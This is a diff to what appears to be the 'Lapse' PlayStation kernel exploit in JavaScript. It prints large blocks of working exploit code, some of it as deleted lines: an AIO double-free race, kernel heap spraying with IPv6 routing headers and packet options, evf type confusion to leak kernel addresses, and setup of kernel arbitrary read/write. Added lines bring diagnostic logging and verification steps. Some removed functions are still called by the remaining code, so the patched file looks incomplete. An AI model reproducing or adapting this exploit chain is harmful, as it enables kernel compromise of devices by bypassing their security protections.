@@ -102,6 +102,7 @@ function process_aio(op, ids, offset = 0, count = ids.length - offset) {
     }
 
     if (op & AIO_OP_DELETE) {
+      logger.debug(`[aio] delete offset=${offset} count=${step}`);
       fn.aio_multi_delete.invoke(ids_offset_addr, step, outs_addr);
     }
 
@@ -110,366 +111,14 @@ function process_aio(op, ids, offset = 0, count = ids.length - offset) {
   }
 }
 
-async function spawn_race_worker(aio_ids_addr, outs_addr) {
-  logger.debug('spawn race worker...');
-
-  await load_script('src/thread.js');
-
-  // Prepare worker
-  race_worker = new Thread('race_worker');
-  await race_worker.init();
-  await race_worker.execute(
-    'register',
-    'kinit',
-    `() => {
-      importScripts('kernel.js');
-
-      pin_to_core(MAIN_CORE);
-      set_rtprio(RTP);
-
-      fn.aio_multi_delete = new NativeFunction(0x296, 'number');
-
-      self.ids_addr = new BInt('${aio_ids_addr}');
-      self.outs_addr = new BInt('${outs_addr}');
-
-      return true;
-    }`,
-  );
-  await race_worker.execute(
-    'register',
-    'aio_delete',
-    `() => {
-      fn.aio_multi_delete.invoke(self.ids_addr, 1, self.outs_addr);
-      
-      return true;
-    }`,
-  );
-
-  await race_worker.execute('kinit');
-
-  logger.debug('race worker spawned !!');
-}
-
-function stop_race_worker() {
-  if (race_worker !== undefined) {
-    logger.debug('terminate race worker...');
-
-    race_worker.terminate();
-    race_worker = undefined;
-
-    logger.debug('race worker terminated !!');
-  }
-}
-
-function verify_reqs2(aio_entry) {
-  // heap addresses are prefixed with 0xffff_xxxx
-  // xxxx is randomized on boot
-  //
-  // heap_prefixes is a array of randomized prefix bits from a group of heap
-  // address candidates. if the candidates truly are from the heap, they must
-  // share a common prefix
-  const heap_prefixes = [];
-  const verify_prefix = (v) => {
-    const word3 = v.shr(0x30).and(0xffff);
-    if (word3.neq(0xffff)) {
-      throw new Error(`${v} not a kernel pointer !!`);
-    }
-
-    const word2 = v.shr(0x20).and(0xffff);
-    if (word2.neq(0xffff)) {
-      heap_prefixes.push(word2);
-    }
-  };
-
-  try {
-    if (aio_entry.ar2_cmd !== AIO_CMD_WRITE) {
-      return false;
-    }
-
-    verify_prefix(aio_entry.ar2_reqs1);
-    verify_prefix(aio_entry.ar2_info);
-    verify_prefix(aio_entry.ar2_batch);
-
-    // check reqs2.ar2_result.state
-    // state is actually a 32-bit value but the allocated memory was
-    // initialized with zeros. all padding bytes must be 0 then
-    if (aio_entry.ar2_result.state <= 0 || aio_entry.ar2_result.state > AIO_STATE_ABORTED) {
-      return false;
-    }
-
-    if (aio_entry.ar2_result._pad !== 0) {
-      return false;
-    }
-
-    // reqs2.ar2_file must be NULL since we passed a bad file descriptor to
-    // aio_submit_cmd()
-    if (aio_entry.ar2_file.neq(0)) {
-      return false;
-    }
-
-    // aio_entry._unk2 can be NULL
-    if (aio_entry._unk2.neq(0)) {
-      verify_prefix(aio_entry._unk2);
-    }
-
-    verify_prefix(aio_entry.ar2_qentry);
-
-    return heap_prefixes.every((v, _, a) => v.eq(a[0]));
-  } catch (e) {
-    return false;
-  }
-}
-
-function find_rthdr_twins() {
-  for (let i = 0; i < NUM_ATTEMPT; i++) {
-    for (let j = 0; j < ipv6_socks.length; j++) {
-      const marker = (j << 0x10) | 0x1337;
-
-      arw.view(spray_rthdr0_addr).setInt32(4, marker, true); // ip6_rthdr0.ip6r0_reserved
-
-      set_rthdr(ipv6_socks[j]);
-    }
-
-    for (let j = 0; j < ipv6_socks.length; j++) {
-      get_rthdr(ipv6_socks[j], ip6_rthdr0.sizeof);
-
-      const marker = arw.view(leak_rthdr0_addr).getInt32(4, true); // ip6_rthdr0.ip6r0_reserved
-      const tag = marker & 0xffff;
-      const idx = marker >>> 0x10;
-      if (tag === 0x1337 && idx in ipv6_socks && idx !== j) {
-        logger.debug(`Found rthdr twins after ${i} iterations !!`);
-
-        rthdr_twins[0] = ipv6_socks[j];
-        rthdr_twins[1] = ipv6_socks[idx];
-
-        const max = Math.max(j, idx);
-        const min = Math.min(j, idx);
-
-        // remove twins from list
-        ipv6_socks.splice(max, 1);
-        ipv6_socks.splice(min, 1);
-
-        // free rthdr from rest of sockets
-        for (const sock of ipv6_socks) {
-          free_rthdr(sock);
-        }
-
-        // replace twins with new sockets
-        ipv6_socks.push(make_socket(AF_INET6, SOCK_DGRAM), make_socket(AF_INET6, SOCK_DGRAM));
-
-        return;
-      }
-    }
-  }
-
-  throw new Error('Unable to find rthdr twins !!');
-}
-
-function make_pktopts_twins() {
-  const tclass_addr = mem.alloc(4);
-  const tclass_len_addr = mem.alloc(4);
-
-  let overwritten = false;
-  for (let i = 0; i < NUM_ATTEMPT; i++) {
-    for (let j = 0; j < ipv6_socks.length; j++) {
-      if (fn.setsockopt.invoke(ipv6_socks[j], IPPROTO_IPV6, IPV6_2292PKTOPTIONS, 0, 0) === -1) {
-        throw new SyscallError(`Unable to set socket option for fd ${ipv6_socks[j]} !!`);
-      }
-    }
-
-    for (let j = 0; j < ipv6_socks.length; j++) {
-      arw.view(tclass_addr).setInt32(0, j, true);
-
-      if (fn.setsockopt.invoke(ipv6_socks[j], IPPROTO_IPV6, IPV6_TCLASS, tclass_addr, 4) === -1) {
-        throw new SyscallError(`Unable to set socket option for fd ${ipv6_socks[j]} !!`);
-      }
-    }
-
-    for (let j = 0; j < ipv6_socks.length; j++) {
-      arw.view(tclass_len_addr).setInt32(0, 4, true);
-
-      if (fn.getsockopt.invoke(ipv6_socks[j], IPPROTO_IPV6, IPV6_TCLASS, tclass_addr, tclass_len_addr) === -1) {
-        throw new SyscallError(`Unable to get socket option for fd ${ipv6_socks[j]} !!`);
-      }
-
-      const idx = arw.view(tclass_addr).getInt32(0, true);
-      if (idx in ipv6_socks && idx !== j) {
-        pktopts_twins[0] = ipv6_socks[j];
-        pktopts_twins[1] = ipv6_socks[idx];
-
-        const max = Math.max(j, idx);
-        const min = Math.min(j, idx);
-
-        // remove twins from list
-        ipv6_socks.splice(max, 1);
-        ipv6_socks.splice(min, 1);
-
-        // replace twins with new sockets, and add pktopts now while new allocs can't
-        // use the double freed memory
-        for (let k = 0; k < pktopts_twins.length; k++) {
-          const sock = make_socket(AF_INET6, SOCK_DGRAM);
-
-          if (fn.setsockopt.invoke(sock, IPPROTO_IPV6, IPV6_TCLASS, tclass_addr, 4) === -1) {
-            throw new SyscallError(`Unable to set socket option for fd ${sock} !!`);
-          }
-
-          ipv6_socks.push(sock);
-        }
-
-        overwritten = true;
-
-        logger.debug(`Found pktopts twins after ${i} iterations !!`);
-
-        break;
-      }
-    }
-
-    if (overwritten) break;
-  }
-
-  mem.free(tclass_addr);
-  mem.free(tclass_len_addr);
-
-  if (!overwritten) {
-    throw new Error('Unable to make pktopts twins !!');
-  }
-}
-
-function init() {
-  logger.info('Environment init started...');
-
-  pin_to_core(MAIN_CORE);
-  set_rtprio(RTP);
-
-  // Prepare spray/leak rthdr0
-  spray_rthdr0_addr = mem.alloc(0x100);
-  spray_rthdr0_len = build_rthdr(spray_rthdr0_addr, 0x80);
-
-  leak_rthdr0_addr = mem.alloc(0x800);
-
-  // Prepare reqs
-  const aio_rw_req_buf = mem.alloc(SceKernelAioRWRequest.sizeof * AIO_MAX_NUM);
-  reqs1 = SceKernelAioRWRequest.new(aio_rw_req_buf);
-
-  make_karw_pipe();
-
-  [block_ss[0], block_ss[1]] = make_socketpair(AF_UNIX, SOCK_STREAM);
-
-  logger.debug(`block_ss: ${block_ss}`);
-
-  // Setup sockets for spraying and initialize pktopts
-  for (let i = 0; i < ipv6_socks.length; i++) {
-    ipv6_socks[i] = make_socket(AF_INET6, SOCK_DGRAM);
-  }
-
-  // Setup sockets for overwriting AIO entry
-  for (let i = 0; i < spray_socks.length; i++) {
-    spray_socks[i] = make_socket(AF_INET6, SOCK_DGRAM);
-  }
-
-  logger.info('Environment init completed !!');
-}
-
-function cleanup() {
-  logger.info('Environment cleanup started...');
-
-  for (const fd of block_ss) {
-    if (!Number.isFinite(fd) || fd === 0) {
-      continue;
-    }
-
-    if (fn.close.invoke(fd) === -1) {
-      throw new SyscallError(`Unable to close fd ${fd} !!`);
-    }
-  }
-
-  if (spray_ids.some((v) => v !== 0)) {
-    process_aio(AIO_OP_POLL | AIO_OP_DELETE, spray_ids);
-    spray_ids.fill(0);
-  }
-
-  if (block_ids.some((v) => v !== 0)) {
-    process_aio(AIO_OP_WAIT | AIO_OP_DELETE, block_ids);
-  }
-
-  for (const fd of ipv6_socks) {
-    if (!Number.isFinite(fd) || fd === 0) {
-      continue;
-    }
-
-    if (fn.close.invoke(fd) === -1) {
-      throw new SyscallError(`Unable to close fd ${fd} !!`);
-    }
-  }
-
-  for (const fd of spray_socks) {
-    if (!Number.isFinite(fd) || fd === 0) {
-      continue;
-    }
-
-    if (fn.close.invoke(fd) === -1) {
-      throw new SyscallError(`Unable to close fd ${fd} !!`);
-    }
-  }
-
-  for (const fd of pktopts_twins) {
-    if (!Number.isFinite(fd) || fd === 0) {
-      continue;
-    }
-
-    if (fn.close.invoke(fd) === -1) {
-      throw new SyscallError(`Unable to close fd ${fd} !!`);
-    }
-  }
-
-  for (const fd of rthdr_twins) {
-    if (!Number.isFinite(fd) || fd === 0) {
-      continue;
-    }
-
-    if (fn.close.invoke(fd) === -1) {
-      throw new SyscallError(`Unable to close fd ${fd} !!`);
-    }
-  }
-
-  free_karw_pipe();
-
-  stop_race_worker();
-
-  if (reqs1 !== undefined) {
-    mem.free(reqs1.addr);
-  }
-
-  mem.free(spray_rthdr0_addr);
-  mem.free(leak_rthdr0_addr);
-
-  logger.info('Environment cleanup completed !!');
-}
-
-function setup() {
-  logger.info('Environment setup started...');
-
-  logger.info('Block AIO...');
-
-  build_reqs1(NUM_WORKER, block_ss[0]);
-
-  spray_aio(AIO_CMD_READ | AIO_CMD_MULTI, NUM_WORKER, block_ids);
-  logger.debug(`block_ids: ${block_ids.hex()}`);
-
-  logger.info('Spray AIO...');
-
-  build_reqs1(NUM_REQS);
-
-  spray_aio(AIO_CMD_READ, NUM_REQS, spray_ids);
-
-  process_aio(AIO_OP_CANCEL, spray_ids);
-
-  logger.info('Environment setup completed !!');
-}
-
 async function double_free_reqs2() {
   const which_req = NUM_REQS - 1;
   const aio_ids = new Uint32Array(NUM_REQS);
+
+  // Indeks eksplisit untuk memisahkan status poll main thread dari status
+  // delete yang ditulis race worker.
+  const OUTS_MAIN_INDEX = 0;
+  const OUTS_WORKER_INDEX = 1;
 
   build_reqs1(NUM_REQS);
 
@@ -490,7 +139,7 @@ async function double_free_reqs2() {
   arw.view(optval_addr).setInt32(0, 1, true);
 
   if (fn.setsockopt.invoke(server_sock, SOL_SOCKET, SO_REUSEADDR, optval_addr, 4) === -1) {
-    throw new SyscallError(`Unable to set socket option for fd ${sock} !!`);
+    throw new SyscallError(`Unable to set socket option for fd ${server_sock} !!`);
   }
 
   mem.free(optval_addr);
@@ -508,7 +157,13 @@ async function double_free_reqs2() {
   client_linger.l_linger = 1;
 
   let won_race = false;
-  for (let i = 0; i < NUM_ATTEMPT; i++) {
+  const max_attempts = typeof diag !== 'undefined' ? diag.attempts(NUM_ATTEMPT) : NUM_ATTEMPT;
+
+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('RACE_ATTEMPT', `double_free_reqs2 attempts=${max_attempts}`);
+  }
+
+  for (let i = 0; i < max_attempts; i++) {
     logger.debug('Attempt AIO double free race...');
 
     const client_sock = make_socket(AF_INET, SOCK_STREAM);
@@ -541,6 +196,10 @@ async function double_free_reqs2() {
       throw new SyscallError(`Unable to close fd ${client_sock} !!`);
     }
 
+    // Bersihkan status sebelum worker/poll agar attempt sebelumnya tidak
+    // terbaca sebagai bukti kemenangan race pada attempt ini.
+    outs.fill(0);
+
     const race_task = race_worker.execute('aio_delete');
 
     if (fn.sched_yield.invoke() === -1) {
@@ -549,7 +208,8 @@ async function double_free_reqs2() {
 
     process_aio(AIO_OP_POLL, aio_ids, which_req);
 
-    logger.debug(`poll_err: ${outs[0].hex()}`);
+    const pollErr = outs[OUTS_MAIN_INDEX];
+    logger.debug(`poll_err: ${pollErr.hex()}`);
 
     const info_addr = mem.alloc(TCP_INFO_SIZE);
 
@@ -566,29 +226,75 @@ async function double_free_reqs2() {
     mem.free(info_addr);
     mem.free(info_size_addr);
 
-    if (outs[0] !== SCE_KERNEL_ERROR_ESRCH && tcp_state !== TCPS_ESTABLISHED) {
-      // PANIC: double free on the 0x80 malloc zone. important kernel
-      // data may alias
-      process_aio(AIO_OP_DELETE, aio_ids, which_req);
-      won_race = true;
+    // T-201/T-202: keputusan race memakai status index eksplisit + identitas req.
+    const reqId = aio_ids[which_req];
+    const reqGen = i;
+    const observed = pollErr !== SCE_KERNEL_ERROR_ESRCH && tcp_state !== TCPS_ESTABLISHED;
+
+    const reqKey = `aio:${reqId}`;
+
+    if (typeof diag !== 'undefined' && Number.isFinite(reqId) && reqId > 0) {
+      diag.registry.register(reqKey, 'aio_req', 'race');
+    }
+
+    if (typeof diag !== 'undefined') {
+      diag.race({
+        attempt: i,
+        total: max_attempts,
+        outs: pollErr,
+        tcp_state,
+        won: observed,
+        verified: 'pending',
+        req_id: reqId,
+        gen: reqGen,
+        phase: 'detect',
+        delete_called: false,
+      });
     }
 
     await race_task;
 
-    if (won_race) {
-      let verify_won_race = false;
+    let verifiedWin = false;
 
-      const race_errs = outs.slice(0, 2);
-      logger.debug(`race_errs: ${race_errs.hex()}`);
+    if (observed) {
+      const raceErrs = outs.slice(0, OUTS_WORKER_INDEX + 1);
+      logger.debug(`race_errs: ${raceErrs.hex()}`);
 
       // if the code has no bugs then this isn't possible but we keep the
       // check for easier debugging
-      if (race_errs.every((v) => v === 0)) {
+      if (raceErrs.every((v) => v === 0)) {
         logger.info('Looking for rthdr twins...');
 
-        // RESTORE: double freed memory has been reclaimed with harmless data
-        // PANIC: 0x80 malloc zone pointers aliased
-        find_rthdr_twins();
+        try {
+          // RESTORE: double freed memory has been reclaimed with harmless data
+          // PANIC: 0x80 malloc zone pointers aliased
+          find_rthdr_twins();
+        } catch (e) {
+          const reason = `race-verify-exception:${e.message}`;
+          logger.error(`AIO double free verification failed !! ${reason}`);
+
+          if (typeof diag !== 'undefined') {
+            diag.race({
+              attempt: i,
+              total: max_attempts,
+              outs: pollErr,
+              tcp_state,
+              won: observed,
+              verified: false,
+              req_id: reqId,
+              gen: reqGen,
+              phase: 'verify-exception',
+              reason,
+              delete_called: false,
+            });
+
+            diag.taint(reqKey, reason);
+            diag.taint(client_sock, reason);
+            diag.taint(connected_sock, reason);
+          }
+
+          throw new Error(`AIO double free verification failed !! ${reason}`);
+        }
 
         logger.info(`Found rthdr twins: ${rthdr_twins} !!`);
 
@@ -596,15 +302,69 @@ async function double_free_reqs2() {
 
         logger.info('AIO double free achieved !!');
 
-        verify_won_race = true;
-      }
+        verifiedWin = true;
+      } else {
+        // T-204: verifikasi gagal setelah race terlihat menang. Jangan
+        // jalankan AIO_OP_DELETE; tandai resource terkait agar cleanup juga
+        // tidak menutupnya, lalu keluar dengan error terkontrol.
+        const reason = `race-verify-failed:${raceErrs.hex()}`;
+        logger.error(`AIO double free verification failed !! ${reason}`);
 
-      won_race = verify_won_race;
+        if (typeof diag !== 'undefined') {
+          diag.race({
+            attempt: i,
+            total: max_attempts,
+            outs: pollErr,
+            tcp_state,
+            won: observed,
+            verified: false,
+            req_id: reqId,
+            gen: reqGen,
+            phase: 'verify-fail',
+            reason,
+            delete_called: false,
+          });
+
+          diag.taint(reqKey, reason);
+          diag.taint(client_sock, reason);
+          diag.taint(connected_sock, reason);
+        }
+
+        throw new Error(`AIO double free verification failed !! ${reason}`);
+      }
     }
 
-    // MEMLEAK: if we won the race, aio_obj.ao_num_reqs got decremented
-    // twice. this will leave one request undeleted
-    process_aio(AIO_OP_DELETE, aio_ids);
+    if (verifiedWin) {
+      // T-203: AIO_OP_DELETE hanya dijalankan di fase commit, setelah
+      // verifikasi race berhasil.
+      process_aio(AIO_OP_DELETE, aio_ids, which_req);
+
+      // MEMLEAK: if we won the race, aio_obj.ao_num_reqs got decremented
+      // twice. this will leave one request undeleted
+      process_aio(AIO_OP_DELETE, aio_ids);
+
+      won_race = true;
+    }
+
+    if (typeof diag !== 'undefined') {
+      diag.race({
+        attempt: i,
+        total: max_attempts,
+        outs: pollErr,
+        tcp_state,
+        won: observed,
+        verified: verifiedWin,
+        req_id: reqId,
+        gen: reqGen,
+        phase: verifiedWin ? 'commit' : observed ? 'verify-fail' : 'skip',
+        reason: verifiedWin ? 'verified' : observed ? 'not-confirmed' : 'not-observed',
+        delete_called: verifiedWin,
+      });
+
+      if (won_race) {
+        diag.checkpoint('RACE_WON', `attempt=${i + 1}`);
+      }
+    }
 
     if (fn.close.invoke(connected_sock) === -1) {
       throw new SyscallError(`Unable to close fd ${connected_sock} !!`);
@@ -624,385 +384,6 @@ async function double_free_reqs2() {
 
   if (!won_race) {
     throw new Error('AIO double free failed !!');
-  }
-}
-
-function leak_kaddrs() {
-  logger.info('Leak evf started...');
-
-  if (fn.close.invoke(rthdr_twins[1]) === -1) {
-    throw new SyscallError(`Unable to close fd ${rthdr_twins[1]} !!`);
-  }
-
-  rthdr_twins[1] = 0;
-
-  // type confuse a struct evf with a struct ip6_rthdr. the flags of the evf
-  // must be set to >= 0xf00 in order to fully leak the contents of the rthdr
-  let leaked = false;
-  for (let i = 0; i < NUM_ATTEMPT; i++) {
-    const evfs = new Array(NUM_HANDLES);
-
-    for (let i = 0; i < evfs.length; i++) {
-      const marker = (i << 0x10) | 0xf00;
-      evfs[i] = fn.evf_create.invoke('', 0, marker);
-    }
-
-    get_rthdr(rthdr_twins[0], 0x80);
-
-    const marker = arw.view(leak_rthdr0_addr).getInt32(0, true);
-    const tag = marker & 0xffff;
-    const idx = marker >>> 0x10;
-    if (tag === 0xf00 && idx in evfs) {
-      evf = evfs[idx];
-
-      fn.evf_clear.invoke(evf, 0);
-      fn.evf_set.invoke(evf, marker | 1);
-
-      get_rthdr(rthdr_twins[0], 0x80);
-
-      const new_marker = arw.view(leak_rthdr0_addr).getInt32(0, true);
-      const new_tag = new_marker & 0xffff;
-      const new_idx = new_marker >>> 0x10;
-      if (new_tag === (tag | 1) && new_idx === idx) {
-        logger.debug(`evf: ${evf.hex()}`);
-
-        leaked = true;
-
-        logger.debug(`Leaked evf after ${i} iterations !!`);
-
-        evfs.splice(idx, 1);
-      }
-    }
-
-    for (const evf of evfs) {
-      fn.evf_delete.invoke(evf);
-    }
-
-    if (leaked) break;
-  }
-
-  if (!leaked) {
-    throw new Error('Unable to leak evf !!');
-  }
-
-  logger.info('Leaked evf !!');
-
-  // ip6_rthdr0 and evf obj are overlapped by now
-  // corrupt ip6r0_len to leak (0xFF + 1) * 8 bytes [0x800] by setting the evf's flag
-  fn.evf_clear.invoke(evf, 0);
-  fn.evf_set.invoke(evf, 0xff << 8);
-
-  hexdump(leak_rthdr0_addr, 0x80);
-
-  // fields we use from evf:
-  //   struct evf:
-  //     0 u64 flags
-  //     0x28 struct cv cv
-  //     0x38 TAILQ_HEAD(struct evf_waiter) waiters
-  //
-  // evf.cv.cv_description = "evf cv"
-  // string is located at the kernel's mapped ELF file
-  evf_cv_addr = arw.view(leak_rthdr0_addr).getBInt(0x28, true);
-  logger.debug(`evf_cv_addr: ${evf_cv_addr}`);
-
-  // because of TAILQ_INIT(), we have:
-  //
-  // evf.waiters.tqh_last == &evf.waiters.tqh_first
-  //
-  // we now know the address of the kernel buffer we are leaking
-  const kmalloc_addr = arw.view(leak_rthdr0_addr).getBInt(0x40, true).sub(0x38);
-  logger.debug(`kmalloc_addr: ${kmalloc_addr}`);
-
-  // allocate reqs1 arrays at 0x100 kmalloc zone
-  const num_reqs = Math.floor(0x100 / SceKernelAioRWRequest.sizeof);
-  const leak_ids = new Uint32Array(num_reqs * NUM_HANDLES);
-
-  build_reqs1(num_reqs);
-
-  // use reqs1 to fake a aio_info. set .ai_cred (offset 0x10) to offset 4 of
-  // the reqs2 so crfree(ai_cred) will harmlessly decrement the .ar2_ticket
-  // field
-  reqs1.buf = kmalloc_addr.add(4);
-
-  // use reqs1 to fake a aio_batch at offset 0x28.
-  const spray_aio_batch = aio_batch.new(reqs1.addr.add(0x28));
-
-  spray_aio_batch.ar3_num_reqs = 1;
-  spray_aio_batch.ar3_reqs_left = 0;
-  spray_aio_batch.ar3_state = AIO_STATE_COMPLETE;
-  spray_aio_batch.ar3_done = 0;
-
-  // .ar3_lock.lock_object.lo_flags = (
-  //     LO_SLEEPABLE | LO_UPGRADABLE
-  //     | LO_RECURSABLE | LO_DUPOK | LO_WITNESS
-  //     | 6 << LO_CLASSSHIFT
-  //     | LO_INITIALIZED
-  // )
-  spray_aio_batch.lock_object_flags = 0x67b0000;
-
-  // .ar3_lock.lk_lock = LK_UNLOCKED
-  spray_aio_batch.lock_object_lock = 1;
-
-  logger.info('leak reqs2 started...');
-
-  const leak_aio_entry = aio_entry.new(leak_rthdr0_addr);
-
-  let reqs2;
-  leaked = false;
-  for (let i = 0; i < NUM_ATTEMPT; i++) {
-    spray_aio(AIO_CMD_WRITE | AIO_CMD_MULTI, num_reqs, leak_ids);
-
-    // out of bound read on adjacent malloc 0x80 memory
-    get_rthdr(rthdr_twins[0], 0x800);
-
-    for (let j = 1; j < 0x10; j++) {
-      const aio_entry = leak_aio_entry[j];
-      if (verify_reqs2(aio_entry)) {
-        reqs2 = aio_entry;
-
-        logger.debug(`Leaked reqs2 index: ${j}`);
-
-        leaked = true;
-
-        logger.debug(`Leaked reqs2 after ${i} iterations !!`);
-
-        break;
-      }
-    }
-
-    if (leaked) break;
-
-    process_aio(AIO_OP_CANCEL | AIO_OP_POLL | AIO_OP_DELETE, leak_ids);
-  }
-
-  if (!leaked) {
-    throw new Error('Unable to leak reqs2 !!');
-  }
-
-  logger.info('Leaked reqs2 !!');
-
-  hexdump(reqs2.addr, 0x80);
-
-  // reqs1 is allocated from malloc 0x100 zone, so it must be aligned at 0xff..xx00
-  reqs1_addr = reqs2.ar2_reqs1.alignDown(0x100);
-  logger.debug(`reqs1_addr: ${reqs1_addr}`);
-
-  // store for curproc leak later
-  aio_info_addr = reqs2.ar2_info;
-  logger.debug(`aio_info_addr: ${aio_info_addr}`);
-
-  logger.info('Find target_id started...');
-
-  let rest = 0;
-  let found = false;
-  for (let batch = 0; batch < leak_ids.length; batch += num_reqs) {
-    process_aio(AIO_OP_CANCEL, leak_ids, batch, num_reqs);
-
-    // out of bound read on adjacent malloc 0x80 memory
-    get_rthdr(rthdr_twins[0], 0x800);
-
-    if (reqs2.ar2_result.state === AIO_STATE_ABORTED) {
-      target_id = leak_ids[batch];
-      logger.debug(`target_id: ${target_id.hex()}`);
-
-      leak_ids[batch] = 0;
-
-      found = true;
-
-      logger.debug(`Found target_id at batch ${batch / num_reqs} !!`);
-
-      rest = batch + num_reqs;
-      break;
-    }
-  }
-
-  process_aio(AIO_OP_CANCEL, leak_ids, rest);
-  process_aio(AIO_OP_POLL | AIO_OP_DELETE, leak_ids);
-
-  if (!found) {
-    throw new Error('Unable to find target_id !!');
-  }
-
-  logger.info('Found target_id !!');
-
-  hexdump(reqs2.addr, 0x80);
-}
-
-function double_free_reqs1() {
-  const num_batches = 2;
-  const aio_ids = new Uint32Array(num_batches * AIO_MAX_NUM);
-
-  build_reqs1(AIO_MAX_NUM);
-
-  logger.info('Leak AIO queue entry started...');
-
-  fn.evf_delete.invoke(evf);
-
-  let leaked = false;
-  for (let i = 0; i < NUM_ATTEMPT; i++) {
-    spray_aio(AIO_CMD_READ | AIO_CMD_MULTI, AIO_MAX_NUM, aio_ids);
-
-    const len = get_rthdr(rthdr_twins[0], 0x800);
-    const ar2_cmd = arw.view(leak_rthdr0_addr).getInt32(0, true);
-    if (len === 8 && ar2_cmd === AIO_CMD_READ) {
-      leaked = true;
-
-      logger.debug(`Leaked AIO queue entry after ${i} iterations !!`);
-
-      process_aio(AIO_OP_CANCEL, aio_ids);
-
-      break;
-    }
-
-    process_aio(AIO_OP_CANCEL | AIO_OP_POLL | AIO_OP_DELETE, aio_ids);
-  }
-
-  if (!leaked) {
-    throw new Error('Unable to leak AIO queue entry !!');
-  }
-
-  logger.info('Leaked AIO queue entry !!');
-
-  logger.info('Craft AIO queue entry started...');
-
-  // overlap crafted reqs3 (aio_batch) with reqs2 (aio_entry)
-  const spray_aio_entry = aio_entry.new(spray_rthdr0_addr);
-
-  spray_aio_entry.ar2_ticket = 5;
-  spray_aio_entry.ar2_info = reqs1_addr;
-  spray_aio_entry.ar2_batch = reqs1_addr.add(0x28); // fake aio_batch offset
-
-  logger.info('Crafted AIO queue entry !!');
-
-  logger.info('Spray crafted AIO queue entry started...');
-
-  if (fn.close.invoke(rthdr_twins[0]) === -1) {
-    throw new SyscallError(`Unable to close fd ${rthdr_twins[0]} !!`);
-  }
-
-  rthdr_twins[0] = 0;
-
-  let req_id;
-  let overwritten = false;
-  for (let i = 0; i < NUM_ATTEMPT; i++) {
-    for (const sock of spray_socks) {
-      set_rthdr(sock);
-    }
-
-    for (let batch = 0; batch < aio_ids.length; batch += AIO_MAX_NUM) {
-      outs.fill(-1);
-
-      process_aio(AIO_OP_CANCEL, aio_ids, batch, AIO_MAX_NUM);
-
-      const req_idx = outs.indexOf(AIO_STATE_COMPLETE);
-      if (req_idx !== -1) {
-        logger.debug(`req_idx: ${req_idx}`);
-
-        logger.debug(`Found req_idx at batch ${batch / AIO_MAX_NUM} after ${i} iterations !!`);
-
-        const aio_req_idx = batch + req_idx;
-
-        req_id = aio_ids[aio_req_idx];
-        logger.debug(`req_id: ${req_id.hex()}`);
-
-        aio_ids[aio_req_idx] = 0;
-
-        overwritten = true;
-
-        logger.debug(`Overwritten crafted AIO queue entry after ${i} iterations !!`);
-
-        break;
-      }
-    }
-
-    if (overwritten) break;
-  }
-
-  if (!overwritten) {
-    throw new Error('Unable to overwite crafted AIO queue entry !!');
-  }
-
-  logger.info('Overwritten crafted AIO queue entry !!');
-
-  process_aio(AIO_OP_POLL | AIO_OP_DELETE, aio_ids);
-
-  const target_ids = new Uint32Array([req_id, target_id]);
-
-  // enable deletion of target_ids
-  process_aio(AIO_OP_POLL, target_ids);
-
-  const status = outs.slice(0, 2);
-  logger.debug(`target status: ${status.hex()}`);
-
-  // double free on malloc 0x100 by:
-  //   - freeing target_id's aio_object->reqs1
-  //   - freeing req_id's aio_object->aio_entries[x]->ar2_info
-  //   - ar2_info points to same addr as target_id's aio_object->reqs1
-  //
-  // PANIC: double free on the 0x100 malloc zone. important kernel data may alias
-  process_aio(AIO_OP_DELETE, target_ids);
-
-  // we reclaim first since the sanity checking here is longer which makes it
-  // more likely that we have another process claim the memory
-  try {
-    logger.info('Make pktopts twins...');
-
-    // RESTORE: double freed memory has been reclaimed with harmless data
-    // PANIC: 0x100 malloc zone pointers aliased
-    make_pktopts_twins();
-
-    logger.info(`Made pktopts twins: ${pktopts_twins} !!`);
-  } finally {
-    const errs = outs.slice(0, 2);
-
-    logger.debug(`delete errors: ${errs.hex()}`);
-
-    process_aio(AIO_OP_POLL, target_ids);
-
-    const status = outs.slice(0, 2);
-
-    logger.debug(`target status: ${status.hex()}`);
-
-    if (status[0] !== SCE_KERNEL_ERROR_ESRCH) {
-      throw new Error('Bad delete of corrupt AIO request');
-    }
-
-    if (errs.some((v) => v !== 0)) {
-      throw new Error('Bad delete of ID pair');
-    }
-  }
-
-  const leak_aio_entry = aio_entry.new(leak_rthdr0_addr);
-
-  let found = false;
-  for (let i = 0; i < spray_socks.length; i++) {
-    get_rthdr(spray_socks[i], 0x80);
-
-    if (leak_aio_entry.ar2_ticket === 4) {
-      logger.info(`Found dirty rthdr: ${spray_socks[i]} !!`);
-
-      rthdr_twins[0] = spray_socks[i];
-      logger.debug(`dirty_fd: ${rthdr_twins[0]}`);
-
-      found = true;
-
-      // remove dirty from list
-      spray_socks.splice(i, 1);
-
-      // free rthdr from rest of sockets
-      for (const sock of spray_socks) {
-        free_rthdr(sock);
-      }
-
-      // replace dirty with new socket
-      spray_socks.push(make_socket(AF_INET6, SOCK_DGRAM));
-
-      break;
-    }
-  }
-
-  if (!found) {
-    throw new Error('Unable to find dirty rthdr !!');
   }
 }
 
@@ -1117,6 +498,11 @@ function make_karw() {
   if (version.console === 4) {
     kernel_base = evf_cv_addr.sub(impl.k_evf_cv_desc);
     logger.info(`kernel base: ${kernel_base}`);
+
+    if (typeof diag !== 'undefined') {
+      diag.validate_pointer('evf_cv_addr', evf_cv_addr);
+      diag.validate_kernel_base('kernel_base', kernel_base);
+    }
   }
 
   const p = kread8(aio_info_addr.add(8));
@@ -1155,6 +541,15 @@ function make_karw() {
   const victim_pipe_f_data = kread8(victim_pipe_fp);
   logger.debug(`victim_pipe_f_data: ${victim_pipe_f_data}`);
 
+  if (typeof diag !== 'undefined') {
+    diag.validate_pointer('p_fd', p_fd);
+    diag.validate_pointer('fdt_ofiles', fdt_ofiles);
+    diag.validate_pointer('master_pipe_fp', master_pipe_fp);
+    diag.validate_pointer('victim_pipe_fp', victim_pipe_fp);
+    diag.validate_pointer('master_pipe_f_data', master_pipe_f_data);
+    diag.validate_pointer('victim_pipe_f_data', victim_pipe_f_data);
+  }
+
   mem.bset(pktinfo_addr, 0x14);
 
   arw.view(pktinfo_addr).setBInt(0, master_pipe_f_data.add(8), true); // pktopts.ip6po_pktinfo = &((pipe *)master_pipe_fp->f_data)->pipe_buffer.out
@@ -1177,9 +572,18 @@ function make_karw() {
   inc_karw_pipe_refcnt();
 
   logger.info('Achieved kernel ARW !!');
+
+  if (typeof diag !== 'undefined') {
+    diag.log_kv(kv);
+    diag.checkpoint('KARW', 'kv ready');
+  }
 }
 async function exploit_main() {
   logger.info('===LAPSE===');
+
